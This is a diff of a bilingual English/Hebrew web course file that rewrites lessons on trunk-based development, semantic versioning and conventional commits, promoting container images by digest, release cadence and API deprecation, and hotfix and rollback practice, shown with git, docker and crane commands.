+<p>ל-SaaS שעושה deploy כל יום זה רק overhead. features יושבים שבועות על branches, ה-merges גדולים וכואבים, וכדי להבין מה רץ בפרוד צריך עבודת בילוש. ב-2020 הכותב המקורי בעצמו הוסיף הערה שממליצה על flows פשוטים יותר לתוכנה שמשוחררת ברציפות.</p>
+<p>ב-<strong>trunk-based development</strong> כולם עושים merge לשינויים קטנים ל-<code>main</code> לפחות פעם ביום, ו-branch חי שעות. גם עבודה לא גמורה נכנסת, אבל מוסתרת מאחורי <strong>feature flag</strong>, מתג בתוך הקוד. המחקר של DORA מקשר שוב ושוב את דרך העבודה הזאת (עד 3 branches פעילים, merge לפחות פעם ביום, בלי code freezes) עם ביצועי delivery טובים יותר. השווה בין השניים לפי כמה זמן שינוי מחכה:</p>
 <table>
 <tr><th></th><th>Trunk-based</th><th>GitFlow</th></tr>
 <tr><td>אורך חיים של branch</td><td>שעות עד יום-יומיים</td><td>ימים עד שבועות</td></tr>
@@ -425,37 +466,43 @@ window.INFRA.lessons.push({
 <tr><td>Features לא גמורים</td><td>feature flags</td><td>feature branches ארוכים</td></tr>
 <tr><td>מתאים ל</td><td>SaaS, שירותים, continuous delivery</td><td>מוצרים עם גרסאות ותמיכה מקבילה</td></tr>
 </table>
-<p>דרך ביניים שימושית למוצרים: trunk-based development <em>ועוד</em> release branches קצרים שנחתכים מ-main (<code>release/2.3</code>) ומקבלים רק תיקונים ב-cherry-pick.</p>
-<blockquote>💡 Real world: בסקייל, trunk-based צריך <strong>merge queue</strong> (GitHub merge queue, Bors, Mergify): כל PR נבדק מול ה-main העדכני ועוד ה-PR-ים שלפניו בתור, כך ששני PR-ים ירוקים לא יכולים להתחבר ל-main אדום.</blockquote>`
+<p>יש דרך ביניים שימושית למוצרים: trunk-based development <em>ועוד</em> release branches קצרים שנחתכים מ-main (למשל <code>release/2.3</code>) ומקבלים רק תיקונים ב-cherry-pick.</p>
+<blockquote>💡 מהשטח: עם הרבה מפתחים, trunk-based צריך <strong>merge queue</strong> (למשל GitHub merge queue או Mergify). הוא בודק כל PR מול ה-main העדכני ועוד ה-PR-ים שלפניו בתור, ולכן שני PR-ים ירוקים לא יכולים להתחבר ל-main אדום.</blockquote>
+<p>כש-main זז כל היום, איזה commit הוא "גרסה 2.4"?</p>`
       }
     },
     {
-      h: { en: "Semver, conventional commits and changelogs", he: "Semver, conventional commits ו-changelogs" },
+      h: { en: "Version numbers that write themselves", he: "מספרי גרסה שנכתבים לבד" },
       body: {
-        en: `<p><strong>Semantic Versioning</strong>: <code>MAJOR.MINOR.PATCH</code>. MAJOR = breaking change, MINOR = backwards-compatible feature, PATCH = backwards-compatible fix. Pre-releases sort before the release: <code>2.0.0-rc.1 &lt; 2.0.0</code>. Anything in <code>0.y.z</code> may break at any time — which is why consumers of a <code>0.x</code> library pin exactly.</p>
-<p><strong>Conventional Commits</strong> make the version computable from history:</p>
+        en: `<p>A version number is a promise to whoever depends on you. In <strong>Semantic Versioning</strong>, <code>MAJOR.MINOR.PATCH</code>, a MAJOR change breaks something, a MINOR adds a compatible feature, and a PATCH is a compatible fix. A pre-release sorts before the release (<code>2.0.0-rc.1 &lt; 2.0.0</code>). Anything in <code>0.y.z</code> may break at any time, so users of a <code>0.x</code> library pin an exact version.</p>
+<p>If every commit says which kind of change it is, a tool can compute the number. That's what <strong>Conventional Commits</strong> are for. Look at the start of each line, and at the one with <code>!</code>:</p>
 <pre>fix(api): return 404 instead of 500 for unknown order      -&gt; PATCH
 feat(api): add ?status filter to GET /orders                -&gt; MINOR
 feat(api)!: remove deprecated /v1/orders endpoint           -&gt; MAJOR
 
 BREAKING CHANGE: clients must migrate to /v2/orders         (footer also -&gt; MAJOR)</pre>
-<p>Tools turn this into tags and changelogs: <strong>release-please</strong> (opens a standing "Release PR" that accumulates the changelog; merging it tags and creates the GitHub release), <strong>semantic-release</strong> (fully automatic on every merge), <strong>Changesets</strong> (great for JS monorepos with many packages), <strong>git-cliff</strong> (changelog only). Enforce the format with a commitlint check on the PR title when you squash-merge.</p>
-<blockquote>⚠️ Production tip: a changelog is for humans, not a <code>git log</code> dump. Group by Features / Fixes / Breaking, link PRs, and write the breaking-change section as a migration guide. Generated is fine; unedited noise is not.</blockquote>`,
-        he: `<p><strong>Semantic Versioning</strong>: <code>MAJOR.MINOR.PATCH</code>. MAJOR = שינוי שובר, MINOR = feature תואם לאחור, PATCH = תיקון תואם לאחור. גרסאות pre-release ממוינות לפני הגרסה עצמה: <code>2.0.0-rc.1 &lt; 2.0.0</code>. כל דבר ב-<code>0.y.z</code> יכול להישבר בכל רגע — ולכן מי שצורך ספרייה בגרסה <code>0.x</code> נועל גרסה מדויקת.</p>
-<p><strong>Conventional Commits</strong> הופכים את הגרסה לדבר שאפשר לחשב מההיסטוריה:</p>
+<p>The word before the colon chooses the bump. The <code>!</code>, or a <code>BREAKING CHANGE</code> footer, makes it a MAJOR whatever the word is.</p>
+<p>Several tools turn this into tags and changelogs. <strong>release-please</strong> keeps one open "Release PR" that collects the changes, and merging it creates the tag and the GitHub release. <strong>semantic-release</strong> does everything automatically on every merge. <strong>Changesets</strong> suits JS monorepos with many packages, and <strong>git-cliff</strong> writes only the changelog. If you squash-merge, check the format of the PR title with commitlint.</p>
+<blockquote>⚠️ Production tip: a changelog is for people, not a dump of <code>git log</code>. Group it by Features / Fixes / Breaking, link the PRs, and write the breaking part as a migration guide. Generated is fine, unedited noise isn't.</blockquote>
+<p>Now the commit has a number. How do we make sure that what was tested is what runs?</p>`,
+        he: `<p>מספר גרסה הוא הבטחה למי שתלוי בך. ב-<strong>Semantic Versioning</strong>, כלומר <code>MAJOR.MINOR.PATCH</code>, שינוי MAJOR שובר משהו, MINOR מוסיף feature תואם לאחור, ו-PATCH הוא תיקון תואם לאחור. גרסת pre-release ממוינת לפני הגרסה עצמה (<code>2.0.0-rc.1 &lt; 2.0.0</code>). כל דבר ב-<code>0.y.z</code> יכול להישבר בכל רגע, ולכן מי שמשתמש בספרייה בגרסה <code>0.x</code> נועל גרסה מדויקת.</p>
+<p>אם כל commit אומר איזה סוג של שינוי הוא, כלי יכול לחשב את המספר. בשביל זה קיימים <strong>Conventional Commits</strong>. הסתכל על תחילת כל שורה, ועל השורה עם <code>!</code>:</p>
 <pre>fix(api): return 404 instead of 500 for unknown order      -&gt; PATCH
 feat(api): add ?status filter to GET /orders                -&gt; MINOR
 feat(api)!: remove deprecated /v1/orders endpoint           -&gt; MAJOR
 
 BREAKING CHANGE: clients must migrate to /v2/orders         (footer also -&gt; MAJOR)</pre>
-<p>כלים הופכים את זה ל-tags ו-changelogs: <strong>release-please</strong> (פותח "Release PR" קבוע שצובר את ה-changelog; merge שלו יוצר tag ו-GitHub release), <strong>semantic-release</strong> (אוטומטי לגמרי בכל merge), <strong>Changesets</strong> (מצוין ל-monorepos של JS עם הרבה packages), <strong>git-cliff</strong> (רק changelog). אוכפים את הפורמט עם בדיקת commitlint על כותרת ה-PR כשעושים squash-merge.</p>
-<blockquote>⚠️ Production tip: changelog נכתב לבני אדם, הוא לא dump של <code>git log</code>. מקבצים לפי Features / Fixes / Breaking, מקשרים ל-PR-ים, וכותבים את החלק של השינויים השוברים כמדריך מיגרציה. לייצר אותו אוטומטית זה בסדר; רעש שאף אחד לא ערך — לא.</blockquote>`
+<p>המילה שלפני הנקודתיים קובעת איזה מספר עולה. הסימן <code>!</code>, או footer של <code>BREAKING CHANGE</code>, הופך את השינוי ל-MAJOR בלי קשר למילה.</p>
+<p>כמה כלים הופכים את זה ל-tags ול-changelogs. <strong>release-please</strong> מחזיק "Release PR" פתוח אחד שאוסף את השינויים, ו-merge שלו יוצר את ה-tag ואת ה-GitHub release. <strong>semantic-release</strong> עושה הכול אוטומטית בכל merge. <strong>Changesets</strong> מתאים ל-monorepos של JS עם הרבה packages, ו-<strong>git-cliff</strong> כותב רק את ה-changelog. אם עושים squash-merge, בודקים את הפורמט של כותרת ה-PR עם commitlint.</p>
+<blockquote>⚠️ טיפ לפרודקשן: changelog נכתב לבני אדם, הוא לא dump של <code>git log</code>. קבץ אותו לפי Features, אחר כך Fixes ואחר כך Breaking, קשר ל-PR-ים, וכתוב את החלק השובר כמדריך מיגרציה. לייצר אותו אוטומטית זה בסדר, רעש שאף אחד לא ערך זה לא.</blockquote>
+<p>עכשיו ל-commit יש מספר. איך מוודאים שמה שנבדק הוא מה שרץ?</p>`
       }
     },
     {
-      h: { en: "Build once, promote many — by digest", he: "Build once, promote many — לפי digest" },
+      h: { en: "Build once, promote many", he: "בונים פעם אחת, מקדמים הרבה" },
       body: {
-        en: `<p>Rebuilding per environment means staging tested different bytes than prod runs (a new base image, a floating dependency). Build <strong>once</strong>, sign it, then promote the <em>same digest</em>:</p>
+        en: `<p>Many pipelines build the image again for each environment. It's the same commit, so it feels safe. But in between, the base image was updated or a dependency moved, and staging tested different bytes than the ones prod runs.</p>
+<p>So build <strong>once</strong>, sign the result, and promote the <em>same digest</em>. A digest is the hash of the image's content, so it can't point to anything else. In this script, look at what happens after the first block: is anything built again?</p>
 <pre># CI on main: build, push, sign, record the digest
 docker buildx build --push -t ghcr.io/acme/api:sha-3f2a9c1 .
 DIGEST=$(crane digest ghcr.io/acme/api:sha-3f2a9c1)     # sha256:9b1e...
@@ -466,14 +513,16 @@ crane tag ghcr.io/acme/api@$DIGEST staging
 # ...after staging tests + soak:
 crane copy ghcr.io/acme/api@$DIGEST registry.prod.acme.io/api@$DIGEST   # separate prod registry
 </pre>
-<p>In GitOps, promotion is a PR that changes one line in the environment's overlay:</p>
+<p>No. Promotion only moves a pointer (<code>crane tag</code>) or copies the same image to another registry (<code>crane copy</code>). In GitOps it's even smaller, a PR that changes one line:</p>
 <pre># envs/prod/kustomization.yaml
 images:
   - name: ghcr.io/acme/api
     digest: sha256:9b1e4c...        # same digest staging ran for 24h</pre>
-<p>Config differs per environment (replica counts, URLs, secrets references); the artifact does not. Tools like Kargo, Argo CD Image Updater or a simple "promote" workflow automate the PR, and admission policies (Kyverno, Sigstore policy-controller) can require that the prod digest carries a signature and an attestation from the staging test stage.</p>
-<blockquote>💡 Real world: tag images with the git SHA for humans (<code>sha-3f2a9c1</code>) but deploy by digest. A tag can be moved by anyone with push rights; a digest is the content itself.</blockquote>`,
-        he: `<p>בנייה מחדש לכל סביבה אומרת ש-staging בדק בייטים אחרים ממה שרץ בפרוד (base image חדש, dependency שזז). בונים <strong>פעם אחת</strong>, חותמים, ואז מקדמים את <em>אותו digest</em>:</p>
+<p>Configuration does differ between environments: replica counts, URLs, references to secrets. The artifact doesn't. Kargo, Argo CD Image Updater or a simple "promote" workflow can open that PR for you. Admission policies (Kyverno, Sigstore policy-controller) can also require that a prod digest carries a signature, and an attestation, a signed statement, that it passed staging's tests.</p>
+<blockquote>💡 Real world: tag images with the git SHA for people (<code>sha-3f2a9c1</code>), but deploy by digest. Anyone with push rights can move a tag. A digest is the content itself.</blockquote>
+<p>We can release at any moment. Should we?</p>`,
+        he: `<p>הרבה pipelines בונים את ה-image מחדש לכל סביבה. זה אותו commit, אז זה מרגיש בטוח. אבל בינתיים ה-base image התעדכן או ש-dependency זז, ו-staging בדק בייטים אחרים ממה שרץ בפרוד.</p>
+<p>לכן בונים <strong>פעם אחת</strong>, חותמים על התוצאה, ומקדמים את <em>אותו digest</em>. ה-digest הוא ה-hash של תוכן ה-image, ולכן הוא לא יכול להצביע על משהו אחר. בסקריפט, הסתכל מה קורה אחרי הבלוק הראשון: האם משהו נבנה שוב?</p>
 <pre># CI on main: build, push, sign, record the digest
 docker buildx build --push -t ghcr.io/acme/api:sha-3f2a9c1 .
 DIGEST=$(crane digest ghcr.io/acme/api:sha-3f2a9c1)     # sha256:9b1e...
@@ -484,51 +533,70 @@ crane tag ghcr.io/acme/api@$DIGEST staging
 # ...after staging tests + soak:
 crane copy ghcr.io/acme/api@$DIGEST registry.prod.acme.io/api@$DIGEST   # separate prod registry
 </pre>
-<p>ב-GitOps, promotion זה PR שמשנה שורה אחת ב-overlay של הסביבה:</p>
+<p>לא. קידום רק מזיז מצביע (<code>crane tag</code>) או מעתיק את אותו image ל-registry אחר (<code>crane copy</code>). ב-GitOps זה קטן עוד יותר, PR שמשנה שורה אחת:</p>
 <pre># envs/prod/kustomization.yaml
 images:
   - name: ghcr.io/acme/api
     digest: sha256:9b1e4c...        # same digest staging ran for 24h</pre>
-<p>ה-config שונה בין סביבות (מספר replicas, כתובות, הפניות ל-secrets); ה-artifact לא. כלים כמו Kargo, Argo CD Image Updater או workflow פשוט של "promote" עושים אוטומציה ל-PR, ו-admission policies (Kyverno, Sigstore policy-controller) יכולים לחייב שה-digest בפרוד נושא חתימה ו-attestation משלב הטסטים של staging.</p>
-<blockquote>💡 Real world: תתייג images לפי git SHA בשביל בני אדם (<code>sha-3f2a9c1</code>) אבל תעשה deploy לפי digest. Tag כל מי שיש לו הרשאת push יכול להזיז; digest הוא התוכן עצמו.</blockquote>`
+<p>ה-config כן שונה בין סביבות: מספר replicas, כתובות, הפניות ל-secrets. ה-artifact לא. Kargo, או Argo CD Image Updater, או workflow פשוט של "promote" יכולים לפתוח את ה-PR הזה בשבילך. admission policies (כמו Kyverno או Sigstore policy-controller) יכולים גם לחייב שה-digest בפרוד נושא חתימה, ו-attestation, הצהרה חתומה, שהוא עבר את הטסטים של staging.</p>
+<blockquote>💡 מהשטח: תייג images לפי git SHA בשביל בני אדם (<code>sha-3f2a9c1</code>), אבל עשה deploy לפי digest. את ה-tag יכול להזיז כל מי שיש לו הרשאת push. ה-digest הוא התוכן עצמו.</blockquote>
+<p>אנחנו יכולים לשחרר בכל רגע. האם כדאי?</p>`
       }
     },
     {
-      h: { en: "Release trains vs continuous deploy, and versioning APIs", he: "Release trains מול continuous deploy, וגרסאות ל-APIs" },
+      h: { en: "How often to release, and who has to keep up", he: "כמה לשחרר, ומי צריך לעמוד בקצב" },
       body: {
-        en: `<p><strong>Continuous deployment</strong>: every merge that passes gates reaches prod, typically within an hour. Best for services you fully control. <strong>Release trains</strong>: a fixed schedule (weekly, biweekly, every 4 weeks like Chrome since 2021). Whatever is merged and flagged-ready by the cut-off boards; nothing waits for a late feature. Trains suit products where each release has a cost per release (app store review, customer upgrade, on-prem installs, regulated sign-off).</p>
-<p><strong>Versioning a service API</strong> is different from versioning the service: deploy 50 times a day but keep the contract stable. Additive changes (new optional field, new endpoint) need no new version. Breaking changes go through <strong>expand → migrate → contract</strong>: add v2, run both, measure v1 traffic per client, announce with <code>Deprecation</code> and <code>Sunset</code> headers, remove when traffic hits zero (or the date passes). Kubernetes is the model: a GA API version is supported for at least 12 months or 3 releases after deprecation.</p>
-<p><strong>Libraries</strong>: deprecate in a MINOR (warning + replacement), remove only in the next MAJOR, and publish a migration guide. Breaking a library is cheap for you and expensive for every consumer — Hyrum's law says someone depends on your observable behavior, documented or not.</p>
-<p><strong>Mobile and desktop</strong> are where "rollback" stops existing: once v5.2 is on a phone, you cannot pull it back. So: staged rollouts (Google Play percentage rollouts; App Store phased release over 7 days: 1%, 2%, 5%, 10%, 20%, 50%, 100%, which you can pause), kill switches and remote config served by your backend, a server-enforced minimum supported version for forced upgrades, and APIs that tolerate clients several versions old for months. Desktop apps add code signing, macOS notarization and auto-update channels (stable/beta) via frameworks like Sparkle or Squirrel.</p>`,
-        he: `<p><strong>Continuous deployment</strong>: כל merge שעובר את ה-gates מגיע לפרוד, בדרך כלל תוך שעה. הכי מתאים לשירותים שבשליטה מלאה שלך. <strong>Release trains</strong>: לוח זמנים קבוע (שבועי, דו-שבועי, כל 4 שבועות כמו Chrome מאז 2021). מה שעבר merge וסומן מוכן מאחורי flag עד ה-cut-off עולה לרכבת; כלום לא מחכה ל-feature שמאחר. רכבות מתאימות למוצרים שבהם לכל שחרור יש עלות (review של app store, שדרוג אצל הלקוח, התקנות on-prem, אישור רגולטורי).</p>
-<p><strong>גרסאות ל-API של שירות</strong> זה לא אותו דבר כמו גרסאות לשירות עצמו: עושים deploy 50 פעם ביום אבל שומרים על החוזה יציב. שינויים מוסיפים (שדה אופציונלי חדש, endpoint חדש) לא צריכים גרסה חדשה. שינויים שוברים עוברים <strong>expand → migrate → contract</strong>: מוסיפים v2, מריצים את שתיהן, מודדים את התעבורה ל-v1 לפי client, מודיעים עם headers של <code>Deprecation</code> ו-<code>Sunset</code>, ומסירים כשהתעבורה מגיעה לאפס (או כשהתאריך עובר). Kubernetes הוא המודל: גרסת API ב-GA נתמכת לפחות 12 חודשים או 3 releases אחרי ה-deprecation.</p>
-<p><strong>ספריות</strong>: עושים deprecation ב-MINOR (אזהרה + תחליף), מסירים רק ב-MAJOR הבא, ומפרסמים מדריך מיגרציה. לשבור ספרייה זה זול לך ויקר לכל מי שצורך אותה — Hyrum's law אומר שמישהו תלוי בכל התנהגות שאפשר לראות, מתועדת או לא.</p>
-<p><strong>Mobile ו-desktop</strong> זה המקום שבו "rollback" מפסיק להתקיים: ברגע ש-v5.2 על טלפון, אי אפשר למשוך אותה חזרה. לכן: staged rollouts (אחוזי rollout ב-Google Play; ב-App Store יש phased release על פני 7 ימים: 1%, 2%, 5%, 10%, 20%, 50%, 100%, שאפשר לעצור), kill switches ו-remote config שמגיעים מה-backend שלך, גרסה מינימלית נתמכת שנאכפת בשרת בשביל forced upgrade, ו-APIs שסובלים clients ישנים בכמה גרסאות במשך חודשים. אפליקציות desktop מוסיפות code signing, notarization ב-macOS וערוצי auto-update (stable/beta) דרך frameworks כמו Sparkle או Squirrel.</p>`
+        en: `<p>It depends on who installs the release. For a service you fully control, <strong>continuous deployment</strong> fits: every merge that passes the gates reaches prod, typically within an hour. When each release has a cost of its own (app store review, a customer upgrade, an on-prem install, a regulator's signature), use a <strong>release train</strong>. It leaves on a fixed schedule: weekly, biweekly, or like Chrome, every 4 weeks from 2021 and every two weeks since September 2026. What is merged and ready by the cut-off gets on, and nothing waits for a late feature.</p>
+<p><strong>The API of a service</strong> moves at another pace. You may deploy 50 times a day, but the contract stays stable. An optional field or a new endpoint needs no new version. A breaking change goes through <strong>expand → migrate → contract</strong>: add v2, run both, measure the v1 traffic of each client, announce with the <code>Deprecation</code> and <code>Sunset</code> headers, and remove v1 when its traffic reaches zero or the date passes. Kubernetes is even stricter: an API version that is GA may be deprecated, but isn't removed within the same major version.</p>
+<p><strong>Libraries</strong> run inside other people's code. Deprecate in a MINOR, with a warning and a replacement, remove only in the next MAJOR, and publish a migration guide. Breaking a library is cheap for you and expensive for each user. Hyrum's law says that somebody depends on every behavior they can observe, documented or not.</p>
+<p>With <strong>mobile and desktop</strong>, rollback doesn't exist. Once v5.2 is on a phone, you can't take it back. So you release slowly and prepare switches:</p>
+<ul>
+<li><strong>Staged rollouts:</strong> by percentage in Google Play. The App Store has a phased release over 7 days (1%, 2%, 5%, 10%, 20%, 50%, 100%) that you can pause.</li>
+<li><strong>Control from the server:</strong> kill switches, remote config, and a minimum supported version that forces an upgrade.</li>
+<li><strong>Patient APIs:</strong> they tolerate clients several versions old, for months.</li>
+<li><strong>On desktop, also:</strong> code signing, macOS notarization, and auto-update channels (stable/beta) with frameworks like Sparkle or Squirrel.</li>
+</ul>
+<p>On the server we do have a way back. When do we use it?</p>`,
+        he: `<p>תלוי מי מתקין את הגרסה. לשירות שבשליטה מלאה שלך מתאים <strong>continuous deployment</strong>: כל merge שעובר את ה-gates מגיע לפרוד, בדרך כלל תוך שעה. כשלכל שחרור יש מחיר משלו (בדיקה של app store, שדרוג אצל לקוח, התקנת on-prem, חתימה של רגולטור), משתמשים ב-<strong>release train</strong>. הרכבת יוצאת בלוח זמנים קבוע: כל שבוע, כל שבועיים, או כמו Chrome, כל 4 שבועות מאז 2021 וכל שבועיים מאז ספטמבר 2026. מה שעבר merge ומוכן עד ה-cut-off עולה, וכלום לא מחכה ל-feature שמאחר.</p>
+<p><strong>ה-API של שירות</strong> זז בקצב אחר. אתה יכול לעשות deploy 50 פעם ביום, אבל החוזה נשאר יציב. שדה אופציונלי או endpoint חדש לא צריכים גרסה חדשה. שינוי שובר עובר <strong>הרחבה ← מעבר ← צמצום</strong> (expand, migrate, contract): מוסיפים v2, מריצים את שתיהן, מודדים את התעבורה ל-v1 לפי client, מודיעים עם ה-headers של <code>Deprecation</code> ו-<code>Sunset</code>, ומסירים את v1 כשהתעבורה אליה מגיעה לאפס או כשהתאריך עובר. ב-Kubernetes מחמירים עוד יותר: גרסת API שהיא GA יכולה להיות deprecated, אבל לא מוסרת באותה גרסת major.</p>
+<p><strong>ספריות</strong> רצות בתוך קוד של אחרים. עושים deprecation ב-MINOR, עם אזהרה ותחליף, מסירים רק ב-MAJOR הבא, ומפרסמים מדריך מיגרציה. לשבור ספרייה זה זול לך ויקר לכל מי שמשתמש בה. לפי Hyrum's law, מישהו תלוי בכל התנהגות שאפשר לראות, מתועדת או לא.</p>
+<p>ב-<strong>mobile וב-desktop</strong> אין rollback. ברגע ש-v5.2 נמצאת על טלפון, אי אפשר לקחת אותה בחזרה. לכן משחררים לאט ומכינים מתגים:</p>
+<ul>
+<li><strong>Staged rollouts:</strong> לפי אחוזים ב-Google Play. ב-App Store יש phased release על פני 7 ימים, שמתחיל ב-1% וממשיך ל-2%, ל-5%, ל-10%, ל-20%, ל-50% ול-100%, ואפשר לעצור אותו.</li>
+<li><strong>שליטה מהשרת:</strong> kill switches, remote config, וגרסה מינימלית נתמכת שמכריחה לשדרג.</li>
+<li><strong>APIs סבלניים:</strong> הם מקבלים clients ישנים בכמה גרסאות, במשך חודשים.</li>
+<li><strong>וב-desktop גם:</strong> code signing, תהליך notarization ב-macOS, וערוצי auto-update (stable או beta) עם frameworks כמו Sparkle או Squirrel.</li>
+</ul>
+<p>בשרת דווקא יש לנו דרך חזרה. מתי משתמשים בה?</p>`
       }
     },
     {
-      h: { en: "Hotfixes, rollback vs roll-forward", he: "Hotfixes, rollback מול roll-forward" },
+      h: { en: "When it breaks: back or forward?", he: "כשזה נשבר: אחורה או קדימה?" },
       body: {
-        en: `<p><strong>Hotfix flow on trunk-based</strong>: fix lands on <code>main</code> first (so it can never be forgotten in the next release), then is cherry-picked to the release branch if one exists:</p>
+        en: `<p>Say v2.3 is with customers and payments fail on an empty currency. The fix goes into <code>main</code> first, so the next release can't bring the bug back, and is then copied to the release branch. Follow the commit <code>7c1d2e4</code>:</p>
 <pre>git switch main &amp;&amp; git pull
 # PR "fix(payments): guard null currency" merged as 7c1d2e4
 git switch release/2.3
 git cherry-pick -x 7c1d2e4          # -x records the origin commit in the message
 git tag -s v2.3.1 -m "v2.3.1: guard null currency"
 git push origin release/2.3 v2.3.1</pre>
-<p>A hotfix uses the <em>same</em> pipeline with the same gates — maybe a shorter soak, never a manual <code>scp</code> to prod. If your normal pipeline is too slow for an emergency, that is the thing to fix.</p>
-<p><strong>Rollback vs roll-forward</strong> (deeper in <code>rel-deployments</code>): roll back when the previous artifact is known-good and the change is reversible — it is the fastest mitigation, typically minutes (<code>argo rollouts undo</code>, revert the GitOps commit). Roll forward when going back is unsafe: a DB migration already dropped a column, a message format was already consumed downstream, or the fix is one line and the pipeline takes 10 minutes. The design rule that keeps rollback always available: <strong>decouple deploy from release</strong> (flags), and make schema changes expand/contract so version N-1 still runs against the new schema.</p>
-<blockquote>⚠️ Production tip: decide the rollback plan <em>before</em> the deploy and write it in the PR ("rollback = revert; migration 0042 is additive"). At 03:00 nobody should be discovering that the previous image can't read the new data.</blockquote>`,
-        he: `<p><strong>Hotfix ב-trunk-based</strong>: התיקון נכנס קודם ל-<code>main</code> (כדי שאי אפשר יהיה לשכוח אותו ב-release הבא), ואז עובר cherry-pick ל-release branch אם יש כזה:</p>
+<p>The same commit is now in both places, and the message says where it came from. A hotfix goes through the <em>same</em> pipeline and the same gates. The soak, the time it waits in staging, may be shorter, but it's never a manual <code>scp</code> to prod. If your pipeline is too slow for an emergency, fix the pipeline.</p>
+<p>And what do users get in the meantime? <strong>Roll back</strong> when the previous artifact is known to be good and the change is reversible. It's the fastest relief, typically minutes: <code>kubectl argo rollouts undo</code>, or a revert of the GitOps commit. <strong>Roll forward</strong> when going back isn't safe: a migration already dropped a column, or consumers already read messages in a new format. It's also fine when the fix is one line and the pipeline takes 10 minutes.</p>
+<p>Two habits keep rollback possible. <strong>Decouple deploy from release</strong>, so that code reaches prod switched off behind a flag. And change the schema by expand/contract, so that version N-1 still works with the new schema.</p>
+<blockquote>⚠️ Production tip: decide on the rollback <em>before</em> the deploy, and write it in the PR ("rollback = revert; migration 0042 is additive"). At 03:00 nobody should be discovering that the previous image can't read the new data.</blockquote>
+<p>Look again at the release day from the opening. The forty changes go out one at a time, the digest answers which image was tested, and the way back is written in the PR. For ways to expose a release gradually, read <a href="#/lesson/rel-deployments">Safe Deployment Strategies</a>. To measure whether all this helped, continue to <a href="#/lesson/dora-metrics">DORA metrics</a>.</p>`,
+        he: `<p>נניח שגרסה v2.3 אצל לקוחות, ותשלומים נכשלים כשהמטבע ריק. התיקון נכנס קודם ל-<code>main</code>, כדי שהגרסה הבאה לא תחזיר את הבאג, ואז מועתק ל-release branch. עקוב אחרי ה-commit <code>7c1d2e4</code>:</p>
 <pre>git switch main &amp;&amp; git pull
 # PR "fix(payments): guard null currency" merged as 7c1d2e4
 git switch release/2.3
 git cherry-pick -x 7c1d2e4          # -x records the origin commit in the message
 git tag -s v2.3.1 -m "v2.3.1: guard null currency"
 git push origin release/2.3 v2.3.1</pre>
-<p>Hotfix עובר ב-<em>אותו</em> pipeline עם אותם gates — אולי soak קצר יותר, אף פעם לא <code>scp</code> ידני לפרוד. אם ה-pipeline הרגיל שלך איטי מדי בשביל מקרה חירום, זה בדיוק מה שצריך לתקן.</p>
-<p><strong>Rollback מול roll-forward</strong> (בהרחבה ב-<code>rel-deployments</code>): עושים rollback כשה-artifact הקודם ידוע כתקין והשינוי הפיך — זה ה-mitigation הכי מהיר, בדרך כלל דקות (<code>argo rollouts undo</code>, revert ל-commit של GitOps). עושים roll-forward כשלחזור אחורה לא בטוח: migration ל-DB כבר מחקה עמודה, פורמט הודעה כבר נצרך downstream, או שהתיקון הוא שורה אחת וה-pipeline לוקח 10 דקות. כלל התכנון ששומר על rollback תמיד אפשרי: <strong>להפריד deploy מ-release</strong> (flags), ולעשות שינויי schema בשיטת expand/contract כך שגרסה N-1 עדיין רצה מול ה-schema החדש.</p>
-<blockquote>⚠️ Production tip: תחליט על תוכנית ה-rollback <em>לפני</em> ה-deploy ותכתוב אותה ב-PR ("rollback = revert; migration 0042 is additive"). ב-03:00 אף אחד לא אמור לגלות שה-image הקודם לא יודע לקרוא את הדאטה החדש.</blockquote>`
+<p>אותו commit נמצא עכשיו בשני המקומות, וההודעה אומרת מאיפה הוא הגיע. hotfix עובר ב-<em>אותו</em> pipeline ובאותם gates. ה-soak, הזמן שהוא מחכה ב-staging, יכול להיות קצר יותר, אבל זה אף פעם לא <code>scp</code> ידני לפרוד. אם ה-pipeline שלך איטי מדי למקרה חירום, תקן את ה-pipeline.</p>
+<p>ומה המשתמשים מקבלים בינתיים? עושים <strong>rollback</strong> כשידוע שה-artifact הקודם תקין והשינוי הפיך. זאת ההקלה הכי מהירה, בדרך כלל דקות: <code>kubectl argo rollouts undo</code>, או revert ל-commit של GitOps. עושים <strong>roll-forward</strong> כשלא בטוח לחזור: migration כבר מחקה עמודה, או ש-consumers כבר קראו הודעות בפורמט חדש. זה בסדר גם כשהתיקון הוא שורה אחת וה-pipeline לוקח 10 דקות.</p>
+<p>שני הרגלים שומרים על rollback אפשרי. <strong>מפרידים deploy מ-release</strong>, כך שקוד מגיע לפרוד כבוי מאחורי flag. ומשנים schema בשיטת expand/contract, כך שגרסה N-1 עדיין עובדת עם ה-schema החדש.</p>
+<blockquote>⚠️ טיפ לפרודקשן: החלט על ה-rollback <em>לפני</em> ה-deploy, וכתוב אותו ב-PR (למשל <code>rollback = revert; migration 0042 is additive</code>). ב-03:00 אף אחד לא אמור לגלות שה-image הקודם לא יודע לקרוא את הדאטה החדש.</blockquote>
+<p>הסתכל שוב על יום ה-release מהפתיחה. ארבעים השינויים יוצאים אחד-אחד, ה-digest עונה איזה image נבדק, והדרך חזרה כתובה ב-PR. על דרכים לחשוף גרסה בהדרגה, קרא ב-<a href="#/lesson/rel-deployments">אסטרטגיות Deployment בטוחות</a>. כדי למדוד אם כל זה עזר, המשך אל <a href="#/lesson/dora-metrics">מדדי DORA</a>.</p>`
       }
     }
   ],
@@ -607,8 +675,14 @@ window.INFRA.lessons.push({
   minutes: 14,
   title: { en: "Measuring Delivery: DORA, SPACE and DevEx", he: "מדידת delivery: DORA, SPACE ו-DevEx" },
   tldr: {
-    en: "DORA's keys measure throughput (deployment frequency, lead time) and stability (change failure rate, recovery time, rework rate) together; compute them from git, CI/CD and incident data, use them to find bottlenecks, and never turn them into individual targets.",
-    he: "המדדים של DORA מודדים throughput (תדירות deploy, lead time) ויציבות (change failure rate, זמן התאוששות, rework rate) ביחד; מחשבים אותם מ-git, מה-CI/CD ומדאטה של incidents, משתמשים בהם כדי למצוא צווארי בקבוק, ואף פעם לא הופכים אותם ליעדים אישיים."
+    en: "DORA's keys measure throughput (deployment frequency, lead time, recovery time) and stability (change failure rate, rework rate) together; compute them from git, CI/CD and incident data, use them to find bottlenecks, and never turn them into individual targets.",
+    he: "המדדים של DORA מודדים throughput (תדירות deploy, lead time, זמן התאוששות) ויציבות (change failure rate, rework rate) ביחד; מחשבים אותם מ-git, מה-CI/CD ומדאטה של incidents, משתמשים בהם כדי למצוא צווארי בקבוק, ואף פעם לא הופכים אותם ליעדים אישיים."
+  },
+  intro: {
